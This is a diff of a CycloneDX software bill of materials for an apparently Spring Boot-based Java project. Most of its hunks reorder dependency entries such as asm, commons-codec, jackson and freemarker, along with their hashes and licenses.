@@ -1,10 +1,10 @@
 {
   "bomFormat": "CycloneDX",
   "specVersion": "1.5",
-  "serialNumber": "urn:uuid:ebea9aa3-173e-4762-b897-5395d42d5395",
+  "serialNumber": "urn:uuid:6cea88cb-91ae-4b31-9459-d685e0c9e3ce",
   "version": 1,
   "metadata": {
-    "timestamp": "2026-12-03T16:56:40Z",
+    "timestamp": "2026-12-04T08:52:24Z",
     "tools": {
       "components": [
         {
@@ -48,63 +48,6 @@
         {
           "type": "vcs",
           "url": "https://github.com/spring-projects/spring-boot/GITB"
-        }
-      ]
-    },
-    {
-      "type": "library",
-      "bom-ref": "0ec176b1-9558-4adc-9e4c-186c8a3b48de",
-      "group": "org.ow2.asm",
-      "name": "asm",
-      "version": "9.9.1",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "1888ad1f49038441bb2d12aa6dffe396"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "2ceea6ab43bcae1979b2a6d85fc0ca429877e5ab"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "6f3828a215c920059a5efa2fb55c233d6c54ec5cadca99ce1b1bdd10077c7ddd"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "9448b1eeafccfe061a7533a633b3cf7445312f916d372a3b6bbae8747267b6d6a9387fd100aec22bc22160007a819fa9"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "bb43eaca8777c7b2b4bce9fc19f9be5742a736a23415e271643c3e14d3d82f565f6de0e29ebac570ce66b3921ece1ebd4de06abeb633ae28c17891de56973807"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "f59abda303b133b832ad3d81076241d924dce6304dce5a1a60f8d816797dbbc2"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "d42ab2d7dfb1e11b896a1aad31d945639b5aa85ac9b5c2e33fc2e9174c4333eaa018217b58147930fb8017c7f569a6390c242c0e500f5b70600a2100bd08035b"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "b684b8c0bc4d7cb21245b2d9e20e103460686e80b16d2b4ea5452c82948ba74fc2bcb093f4ab1d6b010448da5dc12457"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "BSD-3-Clause",
-            "url": "https://asm.ow2.io/license.html"
-          }
-        }
-      ],
-      "purl": "pkg:maven/org.ow2.asm/asm@9.9.1",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "http://asm.ow2.io/"
         }
       ]
     },
@@ -175,6 +118,63 @@
         {
           "type": "vcs",
           "url": "https://gitlab.ow2.org/asm/asm/"
+        }
+      ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "0ec176b1-9558-4adc-9e4c-186c8a3b48de",
+      "group": "org.ow2.asm",
+      "name": "asm",
+      "version": "9.9.1",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "1888ad1f49038441bb2d12aa6dffe396"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "2ceea6ab43bcae1979b2a6d85fc0ca429877e5ab"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "6f3828a215c920059a5efa2fb55c233d6c54ec5cadca99ce1b1bdd10077c7ddd"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "9448b1eeafccfe061a7533a633b3cf7445312f916d372a3b6bbae8747267b6d6a9387fd100aec22bc22160007a819fa9"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "bb43eaca8777c7b2b4bce9fc19f9be5742a736a23415e271643c3e14d3d82f565f6de0e29ebac570ce66b3921ece1ebd4de06abeb633ae28c17891de56973807"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "f59abda303b133b832ad3d81076241d924dce6304dce5a1a60f8d816797dbbc2"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "d42ab2d7dfb1e11b896a1aad31d945639b5aa85ac9b5c2e33fc2e9174c4333eaa018217b58147930fb8017c7f569a6390c242c0e500f5b70600a2100bd08035b"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "b684b8c0bc4d7cb21245b2d9e20e103460686e80b16d2b4ea5452c82948ba74fc2bcb093f4ab1d6b010448da5dc12457"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "BSD-3-Clause",
+            "url": "https://asm.ow2.io/license.html"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.ow2.asm/asm@9.9.1",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "http://asm.ow2.io/"
         }
       ]
     },
@@ -571,6 +571,57 @@
     },
     {
       "type": "library",
+      "bom-ref": "6a88ce77-6d99-4c31-a031-2f57f68838bd",
+      "group": "org.apache.xmlgraphics",
+      "name": "batik-util",
+      "version": "1.17",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "27e4b764585781f8d8db4ce2d617b143"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "83ef2a8b449444a1d57e91e938522899317a8672"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "a1e4f743c8b80ac682edd4b397faa4ac42de591343036324c80ee8f22973c976"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "cd886db9f7efed4cbb70e022bcf670e3d11c5815094523f92bb43436a43a34de2c7b70266ceb4b51c977e087dcd07f27"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "d18316d086042baa4f664ef635c7b8e6a376b5ef40fca2f5015d7ddac7b6873001d2d695f750cdba4287964f0a047c837ec716c07294295962dee8ed6e90c71e"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "d0c4a09755b50ceca68260eb7278b078a45e68174316a094440ea24738b3a6c4"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "2c51be3e86ba14ac549402dc01040b70d790f9b0240d7997439f2687bf702f6fcb174ca01b71200a45d5735a1ef428cf6ef9138f8c86c3ef5f6f748b5abc3408"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "6f2a47cf58bf589c67f091f3be0d3402fe4a887675a771f9d552034991030069f02df967f34da9bc7b73740db3f3ff2b"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0",
+            "url": "http://www.apache.org/licenses/LICENSE-2.0.txt"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.apache.xmlgraphics/batik-util@1.17"
+    },
+    {
+      "type": "library",
       "bom-ref": "156dbe27-7856-44c7-999c-c8efd8c8f389",
       "group": "org.apache.xmlgraphics",
       "name": "batik-util",
@@ -633,57 +684,6 @@
           "url": "scm:svn:https://svn.apache.org/repos/asf/xmlgraphics/batik/trunk/batik-util/"
         }
       ]
-    },
-    {
-      "type": "library",
-      "bom-ref": "6a88ce77-6d99-4c31-a031-2f57f68838bd",
-      "group": "org.apache.xmlgraphics",
-      "name": "batik-util",
-      "version": "1.17",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "27e4b764585781f8d8db4ce2d617b143"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "83ef2a8b449444a1d57e91e938522899317a8672"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "a1e4f743c8b80ac682edd4b397faa4ac42de591343036324c80ee8f22973c976"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "cd886db9f7efed4cbb70e022bcf670e3d11c5815094523f92bb43436a43a34de2c7b70266ceb4b51c977e087dcd07f27"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "d18316d086042baa4f664ef635c7b8e6a376b5ef40fca2f5015d7ddac7b6873001d2d695f750cdba4287964f0a047c837ec716c07294295962dee8ed6e90c71e"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "d0c4a09755b50ceca68260eb7278b078a45e68174316a094440ea24738b3a6c4"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "2c51be3e86ba14ac549402dc01040b70d790f9b0240d7997439f2687bf702f6fcb174ca01b71200a45d5735a1ef428cf6ef9138f8c86c3ef5f6f748b5abc3408"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "6f2a47cf58bf589c67f091f3be0d3402fe4a887675a771f9d552034991030069f02df967f34da9bc7b73740db3f3ff2b"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0",
-            "url": "http://www.apache.org/licenses/LICENSE-2.0.txt"
-          }
-        }
-      ],
-      "purl": "pkg:maven/org.apache.xmlgraphics/batik-util@1.17"
     },
     {
       "type": "library",
@@ -1056,63 +1056,6 @@
     },
     {
       "type": "library",
-      "bom-ref": "379ab461-b8c6-4eb9-a646-ca779c0bb302",
-      "group": "commons-codec",
-      "name": "commons-codec",
-      "version": "1.20.0",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "3fb10a4c7cc664241cc4ca8a0e10b0b8"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "6a671d1c456a875ff61abec63216f754078bb0ed"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "6af66595f9f6a7bb58ce66518d6888d40b547c366d2262f06676eee19528ff66"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "7fe601e80a50fde9085da26dc45f34c4c53117357755a41097546dd0d0be781665d4e0ef9c71a96177caea7794366e49"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "6a71738f99031685050aadf8579a6ff67ae5fa5b779d7f35e6b9fffcdd524c29ce6d9ba055f2a88b481e80552ae9e61daf09ae8f467c048afb475a763a643097"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "9c609bbbc0842a2699f8237fb87d6aba984b11cbf94876b1a8c58000b13b3af2"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "fde70430f4279c6f09c60091dcb16576f4f6bc204871f548a428a6e7a0434b799726cbcdf8ad60c6953006cebad911aca14065c0e69b4d8da3289aee2de8e6d1"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "bb89bd7ccad8b1fed73b1018909aeb2bc8e0bfab087a7b5bed682db81c6fe01715dad87a5b6b99bc9f80245e7939637c"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0",
-            "url": "https://www.apache.org/licenses/LICENSE-2.0.txt"
-          }
-        }
-      ],
-      "purl": "pkg:maven/commons-codec/commons-codec@1.20.0",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "https://commons.apache.org/proper/commons-codec/"
-        }
-      ]
-    },
-    {
-      "type": "library",
       "bom-ref": "13c66794-7ff7-4e4b-aa9f-589671fed39d",
       "group": "commons-codec",
       "name": "commons-codec",
@@ -1182,6 +1125,63 @@
         {
           "type": "vcs",
           "url": "https://github.com/apache/commons-codec"
+        }
+      ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "379ab461-b8c6-4eb9-a646-ca779c0bb302",
+      "group": "commons-codec",
+      "name": "commons-codec",
+      "version": "1.20.0",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "3fb10a4c7cc664241cc4ca8a0e10b0b8"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "6a671d1c456a875ff61abec63216f754078bb0ed"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "6af66595f9f6a7bb58ce66518d6888d40b547c366d2262f06676eee19528ff66"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "7fe601e80a50fde9085da26dc45f34c4c53117357755a41097546dd0d0be781665d4e0ef9c71a96177caea7794366e49"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "6a71738f99031685050aadf8579a6ff67ae5fa5b779d7f35e6b9fffcdd524c29ce6d9ba055f2a88b481e80552ae9e61daf09ae8f467c048afb475a763a643097"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "9c609bbbc0842a2699f8237fb87d6aba984b11cbf94876b1a8c58000b13b3af2"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "fde70430f4279c6f09c60091dcb16576f4f6bc204871f548a428a6e7a0434b799726cbcdf8ad60c6953006cebad911aca14065c0e69b4d8da3289aee2de8e6d1"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "bb89bd7ccad8b1fed73b1018909aeb2bc8e0bfab087a7b5bed682db81c6fe01715dad87a5b6b99bc9f80245e7939637c"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0",
+            "url": "https://www.apache.org/licenses/LICENSE-2.0.txt"
+          }
+        }
+      ],
+      "purl": "pkg:maven/commons-codec/commons-codec@1.20.0",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "https://commons.apache.org/proper/commons-codec/"
         }
       ]
     },
@@ -1582,63 +1582,6 @@
     },
     {
       "type": "library",
-      "bom-ref": "e0d90358-bcc8-4423-9bb1-6bb697b21503",
-      "group": "org.apache.cxf",
-      "name": "cxf-rt-wsdl",
-      "version": "4.2.0",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "d645a9ba0547cd747aed16f88de8deef"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "3d26cd320c957a176ad5832883b1b1103005483d"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "d738f1b6a37b4a9940220ed7fe963a68c3665301c9ab8d8711651e84eabf7916"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "0e6c843b118f6aff457df53ac6df1f467e903eb49d3282628e49dc085b6b7afa7c870f68b40413c14f9168cca62b0aa2"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "89175c82575a01359b7f022a6e2ca2ab4947927b1f67fc5b2215d50c69dfc7b53f8eaabe0e7ffeb2a05419dec1b22cc8d30ae5cd9dcd1b031da44db2908236ef"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "365ac373bf79ea12170164099cf51bdfaa11c8a0f8f88ac4e68082c714222c1d"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "d878bbf5c324666838109288640adcc38a8b889b2ae10dcdb917931feafc2628b55cc2d1163274f375a8cac71a32074b77136c7fa360c7b328d6f2fd9579434f"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "fe8bd0f90e42a668db06eddccbf8fec20776faf77e0d8eb405f65783e13e48a6075e832bdc526e9a6e3675b4c7b64955"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0",
-            "url": "https://www.apache.org/licenses/LICENSE-2.0.txt"
-          }
-        }
-      ],
-      "purl": "pkg:maven/org.apache.cxf/cxf-rt-wsdl@4.2.0?type=bundle",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "https://cxf.apache.org"
-        }
-      ]
-    },
-    {
-      "type": "library",
       "bom-ref": "c9b1caff-077d-41da-be29-9d9b822ffb18",
       "group": "org.apache.cxf",
       "name": "cxf-rt-wsdl",
@@ -1708,6 +1651,63 @@
         {
           "type": "vcs",
           "url": "https://gitbox.apache.org/repos/asf?p=cxf.git/cxf-parent/cxf-rt-wsdl"
+        }
+      ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "e0d90358-bcc8-4423-9bb1-6bb697b21503",
+      "group": "org.apache.cxf",
+      "name": "cxf-rt-wsdl",
+      "version": "4.2.0",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "d645a9ba0547cd747aed16f88de8deef"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "3d26cd320c957a176ad5832883b1b1103005483d"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "d738f1b6a37b4a9940220ed7fe963a68c3665301c9ab8d8711651e84eabf7916"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "0e6c843b118f6aff457df53ac6df1f467e903eb49d3282628e49dc085b6b7afa7c870f68b40413c14f9168cca62b0aa2"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "89175c82575a01359b7f022a6e2ca2ab4947927b1f67fc5b2215d50c69dfc7b53f8eaabe0e7ffeb2a05419dec1b22cc8d30ae5cd9dcd1b031da44db2908236ef"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "365ac373bf79ea12170164099cf51bdfaa11c8a0f8f88ac4e68082c714222c1d"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "d878bbf5c324666838109288640adcc38a8b889b2ae10dcdb917931feafc2628b55cc2d1163274f375a8cac71a32074b77136c7fa360c7b328d6f2fd9579434f"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "fe8bd0f90e42a668db06eddccbf8fec20776faf77e0d8eb405f65783e13e48a6075e832bdc526e9a6e3675b4c7b64955"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0",
+            "url": "https://www.apache.org/licenses/LICENSE-2.0.txt"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.apache.cxf/cxf-rt-wsdl@4.2.0?type=bundle",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "https://cxf.apache.org"
         }
       ]
     },
@@ -1799,63 +1799,6 @@
     },
     {
       "type": "library",
-      "bom-ref": "73665f28-a595-4417-ab4e-c466b13f1226",
-      "group": "org.freemarker",
-      "name": "freemarker",
-      "version": "2.3.34",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "1704fd3c579385ca5fd0ebcdf50df73c"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "c2fa47a1c3b6dcdfca90e952e51211967a4baa54"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "9a9fb91cd64199232eb1ca9766148a5d30ef8944be5fac051018f96c70c8f6a3"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "3def74003978738e770a121746f2fd5b3f179f117050fac529ba9a6eee104ac7d20f74a1e815f97a5bf451b3f36f0ed1"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "58bc6e157452f6b3a70a7d1bcfb89013e7204e716e267386014f6834fb66a56333fe4b538ef25b651913ab585bfa5c8fa010159d96ab952de42a82edb9552fca"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "22113afa6de5d146e0be2840ffd3103323b87849f020b06f24d9a70f3dfd3571"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "69c49e3ffb693fbeb98515f578c5a1bf1a6f81baf04efb21d8b2cdcbe93d59eff28f3e6d82a785c9c5b27222fc6f1bfa16a33bc08c92ea792a26a5d1b6068df9"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "5636e107cd5406439d57e41ebcfa3cb068e32639941f1b7d780efb5acdb50ee99f7966b9174c52e9cfb27de22666fec6"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0",
-            "url": "http://www.apache.org/licenses/LICENSE-2.0.txt"
-          }
-        }
-      ],
-      "purl": "pkg:maven/org.freemarker/freemarker@2.3.34",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "https://freemarker.apache.org/"
-        }
-      ]
-    },
-    {
-      "type": "library",
       "bom-ref": "b13e226e-7a3c-40c1-babf-0e43686d8e98",
       "group": "org.freemarker",
       "name": "freemarker",
@@ -1920,6 +1863,63 @@
         {
           "type": "vcs",
           "url": "https://git-wip-us.apache.org/repos/asf?p=freemarker.git"
+        }
+      ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "73665f28-a595-4417-ab4e-c466b13f1226",
+      "group": "org.freemarker",
+      "name": "freemarker",
+      "version": "2.3.34",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "1704fd3c579385ca5fd0ebcdf50df73c"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "c2fa47a1c3b6dcdfca90e952e51211967a4baa54"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "9a9fb91cd64199232eb1ca9766148a5d30ef8944be5fac051018f96c70c8f6a3"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "3def74003978738e770a121746f2fd5b3f179f117050fac529ba9a6eee104ac7d20f74a1e815f97a5bf451b3f36f0ed1"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "58bc6e157452f6b3a70a7d1bcfb89013e7204e716e267386014f6834fb66a56333fe4b538ef25b651913ab585bfa5c8fa010159d96ab952de42a82edb9552fca"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "22113afa6de5d146e0be2840ffd3103323b87849f020b06f24d9a70f3dfd3571"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "69c49e3ffb693fbeb98515f578c5a1bf1a6f81baf04efb21d8b2cdcbe93d59eff28f3e6d82a785c9c5b27222fc6f1bfa16a33bc08c92ea792a26a5d1b6068df9"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "5636e107cd5406439d57e41ebcfa3cb068e32639941f1b7d780efb5acdb50ee99f7966b9174c52e9cfb27de22666fec6"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0",
+            "url": "http://www.apache.org/licenses/LICENSE-2.0.txt"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.freemarker/freemarker@2.3.34",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "https://freemarker.apache.org/"
         }
       ]
     },
@@ -2044,6 +2044,63 @@
     },
     {
       "type": "library",
+      "bom-ref": "6ec419c5-05cf-4d1e-b412-ad1f6676edd2",
+      "group": "com.fasterxml.jackson.core",
+      "name": "jackson-core",
+      "version": "2.21.1",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "a526a530a07fd25140dee4695e686051"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "47b013fc85dbb819f3ba51e95a5560d0f1c4121c"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "1edd5f2e49dca5f8e4519957c24b7b3050bd1c7ee883920da33cff031ff1f7c0"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "22047a20191a34eba9c83e3b6d5df5b74b160eea9c5279e3d32d7688e2dcdd791083db1d661ebb7aaf872fe603460f30"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "f4b153a0a7c974620dec3fcfe4a4869c2632ab97f73c2662041af7d0eb0c42ad462bfee8cdcab5542842175b96197df1d910a8841067654f6e763b370c18ccfa"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "a39b1a208b640982042b4ad6f7606a7b6ea537d23034fafd7d3330252e85c178"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "a712ad471cd591149a8d9e8d2ad1795915d1098332d521c32be26e76ea9b18eb84d22d3dd1dd3f008bfb223b89d7a6c33cd621385933735f67d758cb191be9ca"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "44632cb6d9783d4dd883081507ff220c19bd620041791e8f1e63671aa57400d2bc03af732a9a12728b5918e4e7a415e2"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0",
+            "url": "https://www.apache.org/licenses/LICENSE-2.0.txt"
+          }
+        }
+      ],
+      "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core@2.21.1",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "https://github.com/FasterXML/jackson-core"
+        }
+      ]
+    },
+    {
+      "type": "library",
       "bom-ref": "6906feea-9d6a-4f3e-8798-0622c6257883",
       "group": "com.fasterxml.jackson.core",
       "name": "jackson-core",
@@ -2109,43 +2166,43 @@
     },
     {
       "type": "library",
-      "bom-ref": "6ec419c5-05cf-4d1e-b412-ad1f6676edd2",
+      "bom-ref": "5ddd09f6-e816-4bab-841d-2057385ab8d0",
       "group": "com.fasterxml.jackson.core",
-      "name": "jackson-core",
+      "name": "jackson-databind",
       "version": "2.21.1",
       "scope": "required",
       "hashes": [
         {
           "alg": "MD5",
-          "content": "a526a530a07fd25140dee4695e686051"
+          "content": "35fe6cc9ff7990e67f86a92092aa0569"
         },
         {
           "alg": "SHA-1",
-          "content": "47b013fc85dbb819f3ba51e95a5560d0f1c4121c"
+          "content": "5615fb77652bfd386d87b95a1d663e1c0e38b372"
         },
         {
           "alg": "SHA-256",
-          "content": "1edd5f2e49dca5f8e4519957c24b7b3050bd1c7ee883920da33cff031ff1f7c0"
+          "content": "b011eb5202d9ec889e27f1dcbdf6c63f06a76e7a16c0a1b30c6048d556c9a28e"
         },
         {
           "alg": "SHA-384",
-          "content": "22047a20191a34eba9c83e3b6d5df5b74b160eea9c5279e3d32d7688e2dcdd791083db1d661ebb7aaf872fe603460f30"
+          "content": "42101498ef71f5b506c2b445217722949c57f634bc7cd5ca4a7d112faa8edb98b9ff1cce06a23d65389315da0e79cc31"
         },
         {
           "alg": "SHA-512",
-          "content": "f4b153a0a7c974620dec3fcfe4a4869c2632ab97f73c2662041af7d0eb0c42ad462bfee8cdcab5542842175b96197df1d910a8841067654f6e763b370c18ccfa"
+          "content": "837a94e20474d0ad3630663c0112e982914e5cfa3bbf397b8c31d00b68d7fc8e4514458b75dd39cf74edda7e33339504fa845864476786e94812bd36a5a428ee"
         },
         {
           "alg": "SHA3-256",
-          "content": "a39b1a208b640982042b4ad6f7606a7b6ea537d23034fafd7d3330252e85c178"
+          "content": "fb7b4d84416fc38f1b90b3e4dcd4ad6ffe484e4092530ac459d18b48a146479d"
         },
         {
           "alg": "SHA3-512",
-          "content": "a712ad471cd591149a8d9e8d2ad1795915d1098332d521c32be26e76ea9b18eb84d22d3dd1dd3f008bfb223b89d7a6c33cd621385933735f67d758cb191be9ca"
+          "content": "17eb42ce90e339d66509adbb429296eafd283c72229c81deec2ca78e9e941c692b4ace7595f0fe5c5eb54b5bac93c7b3ab146be992ba9d974d2e388a2a964543"
         },
         {
           "alg": "SHA3-384",
-          "content": "44632cb6d9783d4dd883081507ff220c19bd620041791e8f1e63671aa57400d2bc03af732a9a12728b5918e4e7a415e2"
+          "content": "0ca6e7f95c5600ff88712faec79a9f45438908abfdbb9367ceef7e3ccf37256212db617509fc68efae0d919418210777"
         }
       ],
       "licenses": [
@@ -2156,11 +2213,11 @@
           }
         }
       ],
-      "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core@2.21.1",
+      "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-databind@2.21.1",
       "externalReferences": [
         {
           "type": "website",
-          "url": "https://github.com/FasterXML/jackson-core"
+          "url": "https://github.com/FasterXML/jackson"
         }
       ]
     },
@@ -2231,63 +2288,6 @@
     },
     {
       "type": "library",
-      "bom-ref": "5ddd09f6-e816-4bab-841d-2057385ab8d0",
-      "group": "com.fasterxml.jackson.core",
-      "name": "jackson-databind",
-      "version": "2.21.1",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "35fe6cc9ff7990e67f86a92092aa0569"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "5615fb77652bfd386d87b95a1d663e1c0e38b372"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "b011eb5202d9ec889e27f1dcbdf6c63f06a76e7a16c0a1b30c6048d556c9a28e"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "42101498ef71f5b506c2b445217722949c57f634bc7cd5ca4a7d112faa8edb98b9ff1cce06a23d65389315da0e79cc31"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "837a94e20474d0ad3630663c0112e982914e5cfa3bbf397b8c31d00b68d7fc8e4514458b75dd39cf74edda7e33339504fa845864476786e94812bd36a5a428ee"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "fb7b4d84416fc38f1b90b3e4dcd4ad6ffe484e4092530ac459d18b48a146479d"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "17eb42ce90e339d66509adbb429296eafd283c72229c81deec2ca78e9e941c692b4ace7595f0fe5c5eb54b5bac93c7b3ab146be992ba9d974d2e388a2a964543"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "0ca6e7f95c5600ff88712faec79a9f45438908abfdbb9367ceef7e3ccf37256212db617509fc68efae0d919418210777"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0",
-            "url": "https://www.apache.org/licenses/LICENSE-2.0.txt"
-          }
-        }
-      ],
-      "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-databind@2.21.1",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "https://github.com/FasterXML/jackson"
-        }
-      ]
-    },
-    {
-      "type": "library",
       "bom-ref": "08344f68-bef4-4b77-98c5-2862dae09815",
       "group": "com.fasterxml.jackson.dataformat",
       "name": "jackson-dataformat-cbor",
@@ -2340,6 +2340,63 @@
         {
           "type": "website",
           "url": "https://github.com/FasterXML/jackson-dataformats-binary"
+        }
+      ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "338a6ceb-a976-414d-8993-40e5c029a769",
+      "group": "com.sun.xml.bind",
+      "name": "jaxb-core",
+      "version": "4.0.6",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "3455169e66654fa6c709aac57a360751"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "e3e1a6a8b0bb31c4304118a18bafa06cfb19a03c"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "22b7e93e9e25cf1264fd436e0ffaa54bb05aa8b076acbee1a5325386cb8f80b8"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "1be3963b6afcd1e12c350df8d8d129ffdb36659490ec03bd9008c56fbd43ae552b840155adedd565eb22935b9c7b8ed1"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "aa39f015924e58b764bde81e1215e22fdb16e79b7b78b690710e5f409e310b223ed46bf8b624d7cf3a5b7ec4c73881c75c7f27838d25643028b24ce18cc78d85"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "5145ad5983b2fee768faf49cf3e57a874583aef2fc0b04441d9753f0b0c64e4e"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "11387c6438b691cc5884e6f1e281e69662ebc6888e56211a57a077fddf1f35e16570ae866f10b4cdb7907f39fc4f8eff182c583157ae26b6b8e815ff3e822d30"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "06cf554b13da9e7ec84a8e9a8c7c2b996a72c5423021a5ccd362580cb8fb835c3130a23c479877b94faf851617922d85"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
